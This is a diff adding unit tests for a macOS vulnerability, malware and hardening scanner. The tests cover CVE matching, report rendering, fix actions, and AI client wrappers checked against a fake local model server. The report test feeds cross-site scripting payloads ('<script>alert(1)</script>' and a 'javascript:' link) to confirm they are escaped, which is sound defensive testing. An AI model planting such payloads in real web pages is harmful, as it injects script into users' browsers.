+                  '\tTitle: macOS Tahoe 26.2, Version: 26.2, Size: 3000000KiB, Recommended: YES, Action: restart,\n'
+                  '* Label: Safari26.2\n\tTitle: Safari, Version: 26.2, Size: 200000KiB, Recommended: YES,\n')
+        self.assertEqual(hardening.parse_pending_updates(listed), [('macOS Tahoe 26.2', True), ('Safari', False)])
+
+
+class Reports(unittest.TestCase):
+    def test_html_escapes_what_it_shows(self):
+        nasty = '<script>alert(1)</script>'
+        cves = [cfg_cve('CVE-X', ('cpe:2.3:a:videolan:vlc_media_player:*:*:*:*:*:*:*:*', {'ee': '99'}))]
+        cves[0]['desc'] = nasty
+        cves[0]['refs'] = [['javascript:alert(1)', '']]
+        found = match(cves, inv(app('VLC', '3.0.16'), app('Contoso ' + nasty, '1.0')))
+        result = {'meta': {'host': nasty, 'os_label': 'x', 'generated': 'now', 'notes': [],
+                           'database': {'records': 1}},
+                  'inventory': {'software': []},
+                  'vulnerabilities': {'findings': fix_matrix.build_matrix(found['findings']), 'name_matches': [],
+                                      'plan': fix_matrix.build_plan(found['findings']),
+                                      'coverage': found['coverage'], 'superseded': 0, 'unversioned': 0},
+                  'virus': None,
+                  'malware': {'findings': [{'severity': 'High', 'category': 'File', 'title': nasty,
+                                            'detail': nasty, 'path': nasty, 'fix': ''}],
+                              'stats': {}, 'notes': [nasty]},
+                  'hardening': None}
+        html = report.render_html(result)
+        self.assertNotIn(nasty, html)
+        self.assertNotIn('href="javascript', html)
+        self.assertIn('CVE-X', html)
+        self.assertEqual(report.first_steps(result)[0][0], 'High')
+
+
+class CommandLine(unittest.TestCase):
+    def test_demo_run(self):
+        import io
+        from contextlib import redirect_stdout
+        import macvulnscan
+        with tempfile.TemporaryDirectory() as out:
+            buf = io.StringIO()
+            with redirect_stdout(buf):
+                code = macvulnscan.main(['--demo', '--out', out])
+            self.assertEqual(code, 2)  # the sample Mac has exploited CVEs
+            files = sorted(os.listdir(out))
+            self.assertEqual(sorted(f.rsplit('.', 1)[1] for f in files), ['csv', 'html', 'json', 'sh'])
+            with open(os.path.join(out, [f for f in files if f.endswith('.json')][0]), encoding='utf-8') as f:
+                data = json.load(f)
+            vuln = data['vulnerabilities']
+            self.assertGreater(len(vuln['findings']), 50)
+            self.assertTrue(any(p['component'] == 'os' for p in vuln['plan']))
+            self.assertTrue(any(p['method'] == 'brew' for p in vuln['plan']))
+            self.assertIsNone(data['malware'])  # host checks do not run on sample data
+            self.assertIn('Demo run', buf.getvalue())
+
+
+class FixActions(unittest.TestCase):
+    GIT = {'product': 'git', 'component': 'app', 'confidence': 'mapped', 'method': 'brew', 'brew': 'git',
+           'command': 'brew upgrade git', 'cves': ['CVE-2026-1111'], 'steps': ['Run its command.']}
+
+    def test_plan_entries(self):
+        a = actions.plan_action(self.GIT)
+        self.assertEqual(a['run'], [('git', 'brew upgrade git')])
+        self.assertFalse(a['admin'])
+        self.assertEqual(a['open'][1], 'https://nvd.nist.gov/vuln/detail/CVE-2026-1111')
+        py = {'product': 'Python 3.13.14 (python.org)', 'method': 'manual', 'confidence': 'mapped', 'command': '',
+              'steps': ['Install the current Python 3.13 from python.org.'], 'cves': []}
+        a = actions.plan_action(py)
+        self.assertEqual((a['run'], a['open'][:2]), ([], ('Open python.org', 'https://python.org')))
+        mac = {'product': 'macOS', 'component': 'os', 'method': 'softwareupdate', 'confidence': 'mapped',
+               'command': 'open "x"', 'cves': ['CVE-2026-2222']}
+        self.assertEqual(actions.plan_action(mac), {'run': [], 'admin': False, 'caution': '',
+                                                    'open': actions.SOFTWARE_UPDATE})
+        self.assertEqual(actions.plan_action(dict(mac, method='appstore'))['open'], actions.APP_STORE)
+        named = dict(self.GIT, confidence='name', steps=["Update it from the vendor's site."],
+                     cves=['not-a-cve', 'CVE-2026-3333'])
+        a = actions.plan_action(named)
+        self.assertEqual(a['run'], [])  # a name-only match is never run
+        self.assertEqual(a['open'][1], 'https://nvd.nist.gov/vuln/detail/CVE-2026-3333')
+
+    def test_run_all_skips_name_matches(self):
+        plan = [self.GIT, dict(self.GIT, product='Other', confidence='name'),
+                dict(self.GIT, product='Firefox', cask='firefox', brew='', command='brew upgrade --cask firefox')]
+        a = actions.run_all_action(plan)
+        self.assertFalse(a['admin'])
+        self.assertEqual([label for label, _c in a['run']], ['git', 'Firefox'])
+
+    def test_settings(self):
+        fw = actions.setting_action({'id': 'firewall', 'title': 'Firewall is on', 'caution': 'x',
+                                     'commands': ['sudo /usr/libexec/ApplicationFirewall/socketfilterfw '
+                                                  '--setglobalstate on']})
+        self.assertTrue(fw['admin'])
+        self.assertIn('Network-Settings', fw['open'][1])
+        self.assertEqual(fw['caution'], 'x')
+        lock = actions.setting_action({'id': 'screen-lock', 'title': 'Lock',
+                                       'commands': ['sysadminctl -screenLock immediate -password -']})
+        self.assertFalse(lock['admin'])
+        os_check = actions.setting_action({'id': 'os-supported', 'title': 'Supported', 'commands': [
+            'open "x-apple.systempreferences:com.apple.Software-Update-Settings.extension"']})
+        self.assertEqual((os_check['run'], os_check['open']), ([], actions.SOFTWARE_UPDATE))
+        self.assertIsNone(actions.setting_action({'id': 'no-such-check', 'commands': []})['open'])
+
+    def test_malware_and_virus(self):
+        here = os.path.abspath(__file__)
+        a = actions.malware_action({'category': 'Process', 'path': here})
+        self.assertEqual(a['open'], ('Show in Finder', here, True))
+        self.assertEqual(a['run'], [])
+        gone = {'category': 'Autorun', 'path': os.path.join(os.path.dirname(here), 'no-such-file')}
+        self.assertEqual(actions.malware_action(gone)['open'], actions.LOGIN_ITEMS)
+        self.assertIsNone(actions.malware_action({'category': 'File'})['open'])
+        self.assertEqual(actions.virus_action({})['open'], actions.PRIVACY_SECURITY)
+
+    def test_shell_script(self):
+        script = actions.shell_script("Bob's Mac", [('A', 'brew upgrade a'), ('B', 'sudo thing')])
+        lines = script.splitlines()
+        self.assertEqual(lines[0], '#!/bin/bash')
+        self.assertIn("Bob'\\''s Mac", script)
+        self.assertIn('brew upgrade a', lines)
+        self.assertIn('sudo thing', lines)
+        self.assertTrue(any('[2/2] B' in line for line in lines))
+
+
+class FakeModelServer(BaseHTTPRequestHandler):
+    """Answers like LM Studio. Model 'streamer' streams its reasoning and answer, 'broken'
+    gets HTTP 500 and 'locked' 401, the rest one JSON answer. With reject_max_tokens set,
+    a body carrying max_tokens gets the 400 newer OpenAI models send."""
+    requests = []
+    reject_max_tokens = False
+
+    def log_message(self, *args):
+        pass
+
+    def _send(self, code, data):
+        body = json.dumps(data).encode('utf-8')
+        self.send_response(code)
+        self.send_header('Content-Type', 'application/json')
+        self.send_header('Content-Length', str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):
+        self._send(200, {'data': [{'id': 'qwen'}, {'id': 'gemma'}, {'id': 'text-embedding-nomic-embed-text-v1.5'}]})
+
+    def do_POST(self):
+        body = json.loads(self.rfile.read(int(self.headers['Content-Length'])))
+        FakeModelServer.requests.append((self.headers.get('Authorization'), body))
+        if body['model'] == 'broken':
+            return self._send(500, {'error': 'model crashed'})
+        if body['model'] == 'locked':
+            return self._send(401, {'error': 'bad key'})
+        if self.reject_max_tokens and 'max_tokens' in body:
+            return self._send(400, {'error': {'message': "Unsupported parameter: 'max_tokens'"}})
+        if body['model'] == 'streamer' and body.get('stream'):
+            self.send_response(200)
+            self.send_header('Content-Type', 'text/event-stream')
+            self.end_headers()
+            for delta in ({'role': 'assistant'}, {'reasoning_content': 'Which'}, {'reasoning_content': ' one?'},
+                          {'content': '{"ok"'}, {'content': ': 2}'}):
+                self.wfile.write(b'data: %s\n\n' % json.dumps({'choices': [{'delta': delta}]}).encode('utf-8'))
+            self.wfile.write(b'data: [DONE]\n\n')
+            return
+        self._send(200, {'choices': [{'message': {'content': '<think>which one?</think>{"ok": 1}'}}]})
+
+
+class AiClients(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.server = ThreadingHTTPServer(('127.0.0.1', 0), FakeModelServer)
+        threading.Thread(target=cls.server.serve_forever, daemon=True).start()
+        cls.url = 'http://127.0.0.1:%d' % cls.server.server_address[1]
+
+    @classmethod
+    def tearDownClass(cls):
+        cls.server.shutdown()
+        cls.server.server_close()
+
+    def setUp(self):
+        FakeModelServer.requests = []
+        FakeModelServer.reject_max_tokens = False
+
+    def test_local_server(self):
+        client = ai.make_client('local', self.url + '/v1/', 'qwen')
+        self.assertEqual(client.models(), ['gemma', 'qwen'])
+        self.assertEqual(client.ask('sys', 'question'), '{"ok": 1}')  # reasoning left out
+        auth, body = FakeModelServer.requests[0]
+        self.assertIsNone(auth)
+        self.assertEqual([m['role'] for m in body['messages']], ['system', 'user'])
+        self.assertEqual((body['max_tokens'], body['stream']), (8000, True))
+
+    def test_streamed_answer(self):
+        client = ai.make_client('local', self.url, 'streamer')
+        seen = []
+        client.progress = seen.append
+        self.assertEqual(client.ask('sys', 'question'), '{"ok": 2}')
+        self.assertEqual(seen[0], 'reasoning, 0 tokens')  # the first chunk carries only the role
+
+    def test_hosted_api_parameters(self):
+        FakeModelServer.reject_max_tokens = True
+        client = ai.make_client('openai', self.url, 'qwen', 'test-key')
+        self.assertEqual(client.ask('sys', 'question', max_tokens=100), '{"ok": 1}')
+        self.assertEqual(len(FakeModelServer.requests), 2)
+        auth, body = FakeModelServer.requests[1]
+        self.assertEqual(auth, 'Bearer test-key')
+        self.assertEqual(body['max_completion_tokens'], 100)
+        self.assertNotIn('temperature', body)
+        with self.assertRaises(ai.ModelError):
+            ai.make_client('openai', self.url, 'qwen', '')
+
+    def test_errors_read_well(self):
+        with self.assertRaisesRegex(ai.ModelError, 'HTTP 500'):
+            ai.make_client('local', self.url, 'broken').ask('s', 'u')
+        with self.assertRaisesRegex(ai.ModelError, 'check the API key'):
+            ai.make_client('local', self.url, 'locked').ask('s', 'u')
+        with self.assertRaisesRegex(ai.ModelError, 'Choose a model'):
+            ai.make_client('local', self.url, '').ask('s', 'u')
+        with self.assertRaisesRegex(ai.ModelError, 'http://'):
+            ai.make_client('local', '127.0.0.1:1234', 'x')
+        sock = socket.socket()
+        sock.bind(('127.0.0.1', 0))
+        port = sock.getsockname()[1]
+        sock.close()
+        with self.assertRaisesRegex(ai.ModelError, 'Could not reach'):
+            ai.OpenAIStyleClient('http://127.0.0.1:%d' % port, 'x', timeout=5).ask('s', 'u')
+
+    def test_claude_without_credentials(self):
+        class FakeSdk:
+            class AnthropicError(Exception):
+                pass
+
+        def no_auth():
+            raise TypeError('"Could not resolve authentication method. Expected one of api_key, auth_token"')
+
+        client = object.__new__(ai.AnthropicClient)  # no SDK needed for the error handling
+        client._sdk = FakeSdk
+        with self.assertRaisesRegex(ai.ModelError, 'ant auth login'):
+            client._call(no_auth)
+        with self.assertRaises(TypeError):
+            client._call(lambda: len(None))
+
+    def test_claude_request_options(self):
+        beta, kw = ai.claude_request(ai.DEFAULT_CLAUDE_MODEL, 'sys', 'question')
+        self.assertTrue(beta)
+        self.assertEqual((kw['system'], kw['messages']), ('sys', [{'role': 'user', 'content': 'question'}]))
+        self.assertEqual(kw['betas'], ['server-side-fallback-2026-07-01'])
+        self.assertEqual(kw['fallbacks'], 'default')
+        self.assertEqual(kw['output_config'], {'effort': 'medium'})
+        beta, kw = ai.claude_request('claude-sonnet-4-6', 's', 'u')
+        self.assertFalse(beta)
+        self.assertEqual(kw['output_config'], {'effort': 'medium'})
+        self.assertNotIn('betas', kw)
+        beta, kw = ai.claude_request('claude-haiku-4-5', 's', 'u')
+        self.assertFalse(beta)
+        self.assertNotIn('output_config', kw)
+
+
+class StubModel:
+    label = 'stub model'
+
+    def __init__(self, answer):
+        self.answer, self.prompts = answer, []
+
+    def ask(self, system, user):
+        self.prompts.append(user)
+        return self.answer
+
+
+class AiMapping(unittest.TestCase):
+    CVES = [cfg_cve('CVE-9', ('cpe:2.3:a:acme:widget_pro:*:*:*:*:*:*:*:*', {'ee': '4.0'})),
+            cfg_cve('CVE-8', ('cpe:2.3:a:acme:widget_pro_sync_plugin:*:*:*:*:*:*:*:*', {'ee': '9.0'})),
+            cfg_cve('CVE-L', ('cpe:2.3:a:acme:widget_pro_' + 'x' * 80 + ':*:*:*:*:*:*:*:*', {'ee': '9.0'}))]
+    ITEM = app('Widget Pro', '3.2.0', 'Acme Inc.')
+
+    def test_only_offered_names_are_kept(self):
+        client = StubModel('{"names": ["acme:widgetpro", "ACME:WidgetPro", "acme:made_up"], '
+                           '"reason": "Same program."}')
+        s = ai.suggest_mapping(client, MemoryStore(self.CVES), self.ITEM)
+        self.assertEqual(s['candidates'], 2)  # the 80+ character name is not offered
+        self.assertIn('acme:widgetprosyncplugin (1)', client.prompts[0])
+        self.assertEqual(s['names'], ['acme:widgetpro'])
+        self.assertEqual(s['rejected_names'], ['acme:made_up'])
+        entry = s['entry']
+        self.assertEqual(entry['names'], [['acme', 'widgetpro']])
+        self.assertNotIn('winget', entry)
+        self.assertTrue(re.search(entry['match'], 'widget pro'))
+        self.assertFalse(re.search(entry['match'], 'widget professional'))
+        self.assertIn('stub model', entry['source'])
+
+    def test_no_candidates_means_no_question(self):
+        client = StubModel('{}')
+        s = ai.suggest_mapping(client, MemoryStore(self.CVES), app('Zzqx', '1.0'))
+        self.assertEqual((s['candidates'], s['entry'], client.prompts), (0, None, []))
+        with self.assertRaises(ai.ModelError):
+            ai.suggest_mapping(StubModel('no idea'), MemoryStore(self.CVES), self.ITEM)
+
+    def test_extract_json(self):
+        fenced = '''Sure.
+```json
+{"names": ["a:b"]}
+```'''
+        self.assertEqual(ai.extract_json(fenced), {'names': ['a:b']})
+        self.assertEqual(ai.extract_json('<think>maybe {"x": 0}</think>{"y": 1}'), {'y': 1})
+        for bad in ('no idea', '{"a": }'):
+            with self.assertRaises(ai.ModelError):
+                ai.extract_json(bad)
+
+    def test_approved_mapping_reaches_the_matcher(self):
+        with tempfile.TemporaryDirectory() as d:
+            path = os.path.join(d, 'data', matcher.USER_PRODUCTS_FILE)
+            self.assertEqual(matcher.load_user_products(path), [])
+            entry = {'match': '^widget pro(?![a-z0-9])', 'names': [['acme', 'old']], 'update': '', 'line': 1,
+                     'program': 'Widget Pro'}
+            matcher.save_user_product(path, entry)
+            matcher.save_user_product(path, dict(entry, names=[['acme', 'widget_pro']]))
+            saved = matcher.load_user_products(path)
+            self.assertEqual([e['names'] for e in saved], [[['acme', 'widget_pro']]])
+            try:
+                self.assertEqual(matcher.use_user_products(saved), 1)
+                r = match(self.CVES, inv(self.ITEM))
+                self.assertEqual(ids(r), ['CVE-9'])
+                self.assertEqual(r['findings'][0]['confidence'], 'confirmed')
+                matcher.use_user_products(saved)
+                self.assertEqual(sum(1 for e in matcher.PRODUCTS if e.get('user')), 1)
+                bad = [{'match': '('}, {'match': 'x', 'names': []}, {'names': [['a', 'b']]},
+                       {'match': 'y', 'names': [['a']]}]
+                self.assertEqual(matcher.use_user_products(bad), 0)
+            finally:
+                matcher.use_user_products([])
+        self.assertFalse(any(e.get('user') for e in matcher.PRODUCTS))
+
+
+class AiMisc(unittest.TestCase):
+    def test_key_reference(self):
+        with self.assertRaises(OSError):
+            ai.unprotect_key('plain-text-key')
+
+    def test_settings_round_trip(self):
+        with tempfile.TemporaryDirectory() as d:
+            s = ai.load_settings(d)
+            self.assertEqual((s['provider'], s['anthropic']), ('local', {}))
+            s['provider'] = 'openai'
+            s['openai'] = {'url': 'https://api.example.com', 'model': 'm'}
+            ai.save_settings(d, s)
+            again = ai.load_settings(d)
+            self.assertEqual((again['provider'], again['openai']['model']), ('openai', 'm'))
+
+    def test_redact(self):
+        home = os.path.expanduser('~')
+        text = ai.redact('Found in %s on %s.' % (os.path.join(home, 'Downloads', 'a.dmg'), platform.node()))
+        self.assertNotIn(home, text)
+        self.assertIn('~/Downloads/a.dmg', text)
+        if len(platform.node()) > 2:
+            self.assertNotIn(platform.node(), text)
+
+    def test_explain_prompt_uses_report_facts(self):
+        entry = {'product': 'Widget Pro', 'installed_version': '3.2.0', 'target_version': '4.0', 'cve_count': 2,
+                 'worst_severity': 'High', 'kev_count': 1, 'command': 'brew upgrade --cask widget-pro',
+                 'cves': ['CVE-9', 'CVE-7']}
+        findings = [{'cve_id': 'CVE-9', 'severity': 'High', 'kev': True, 'description': 'Heap overflow.'}]
+        text = ai.explain_plan_prompt(entry, findings)
+        self.assertIn('CVE-9, High, exploited: Heap overflow.', text)
+        self.assertIn('CVE-7, unknown severity', text)
+        self.assertIn('brew upgrade --cask widget-pro', text)
+        self.assertIn('macOS', ai.EXPLAIN_SYSTEM)
+
+
+try:
+    from mvs import gui
+except ImportError:  # Python built without tkinter
+    gui = None
+
+
+@unittest.skipIf(gui is None, 'tkinter not available')
+class Window(unittest.TestCase):
+    RESULT = {
+        'vulnerabilities': {
+            'findings': [{'severity': 'Critical', 'kev': True}, {'severity': 'High'}, {'severity': 'Low'}],
+            'plan': [{'confidence': 'confirmed'}, {'confidence': 'name'}],
+        },
+        'virus': {'xprotect': {'available': True, 'launch_scans': True}, 'gatekeeper': True,
+                  'detections': [{}, {}],
+                  'findings': [{'severity': 'High', 'title': 'Unresolved detection by XProtect Remediator: X',
+                                'detail': '/tmp/bad', 'fix': 'Restart.'}]},
+        'malware': {'findings': [{'severity': 'Info', 'title': 'noise'},
+                                 {'severity': 'Medium', 'category': 'Process', 'title': 'odd', 'fix': 'Look.'}]},
+        'hardening': [
+            {'status': 'pass', 'severity': 'High', 'title': 'ok', 'current': 'On'},
+            {'id': 'filevault', 'status': 'fail', 'severity': 'Critical', 'title': 'FileVault is on',
+             'current': 'Off', 'why': 'Encrypts the disk.', 'steps': ['Turn it on.'],
+             'commands': ['sudo fdesetup enable']},
+            {'id': 'guest', 'status': 'warn', 'severity': 'High', 'title': 'Guest account is off', 'current': 'On',
+             'caution': 'Guests lose access.'},
+        ],
+    }
+
+    def test_summary_figures(self):
+        s = gui.summarize(self.RESULT)
+        self.assertEqual(s['vuln'], {'total': 3, 'critical': 1, 'high': 1, 'kev': 1, 'products': 1})
+        self.assertEqual(s['virus'], {'on': True, 'realtime': True, 'unresolved': 1, 'detections': 2})
+        self.assertEqual(s['malware'], {'leads': 1, 'serious': 0})
+        self.assertEqual(s['hardening'], {'fail': 1, 'warn': 1, 'pass': 1})
+        off = dict(self.RESULT, virus=dict(self.RESULT['virus'], gatekeeper=False))
+        self.assertFalse(gui.summarize(off)['virus']['on'])
+
+    def test_parts_not_run_are_left_out(self):
+        self.assertEqual(gui.summarize({'vulnerabilities': None, 'virus': None}), {})
+
+    def test_findings_rows(self):
+        rows = gui.findings_rows(self.RESULT)
+        self.assertEqual([r[0] for r in rows], ['Critical', 'High', 'Medium', 'Low'])
+        fv = rows[0]
+        self.assertEqual(fv[2], 'FileVault is on (now: Off)')
+        self.assertIn('Terminal: sudo fdesetup enable', fv[4])
+        self.assertEqual(rows[1][3], '/tmp/bad')
+        # a warning is advice, so it ranks below real problems whatever its own severity
+        self.assertEqual(rows[3][2], 'Guest account is off (now: On)')
+        self.assertIn('Note: Guests lose access', rows[3][4])
+        self.assertTrue(fv[5]['admin'] and fv[5]['run'])
+        self.assertEqual(rows[1][5]['open'], actions.PRIVACY_SECURITY)
+
+
+if __name__ == '__main__':
+    unittest.main()
